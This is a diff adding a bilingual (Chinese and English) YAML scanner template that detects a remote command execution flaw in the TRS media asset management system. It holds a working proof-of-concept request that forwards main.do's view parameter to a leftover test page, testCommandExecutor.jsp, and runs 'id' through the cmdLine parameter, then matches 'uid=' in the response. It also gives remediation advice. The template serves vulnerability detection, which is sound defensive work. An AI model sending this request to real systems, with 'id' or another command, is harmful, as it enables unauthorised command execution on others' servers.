@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-trs-testcommandexecutor-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: "/mas/front/vod/main.do?method=newList&view=forward:/sysinfo/testCommandExecutor.jsp&cmdLine=id&workDir=&pathEnv=&libPathEnv="
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "view 转发到未删除的测试命令执行页，cmdLine 即执行的命令"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      uid=
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: 拓尔思TRS
+Lang:
+  - java
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 拓尔思TRS testCommandExecutor.jsp 远程命令执行漏洞
+    Description: |
+      拓尔思 TRS 媒资管理系统 main.do 的 view 参数可转发到内置测试页 /sysinfo/testCommandExecutor.jsp，cmdLine/workDir 等参数直接作为命令执行环境。
+      判定依据：payload 仅执行 id（只读），响应包含 uid= 即证明命令执行。
+      已知边界：测试文件被删除或 Windows 部署（id 不存在）时不命中。
+    Solution: |
+      删除 testCommandExecutor.jsp 测试文件；对 view 参数做白名单校验。
+  en:
+    Name: TRS testCommandExecutor.jsp RCE
+    Description: |
+      The view parameter of main.do forwards to the built-in test page /sysinfo/testCommandExecutor.jsp whose cmdLine is executed directly. Detection: the payload only runs id; uid= in the response proves execution.
+      Known limits: misses when the test file is removed or on Windows hosts.
+    Solution: |
+      Delete testCommandExecutor.jsp; whitelist the view parameter.
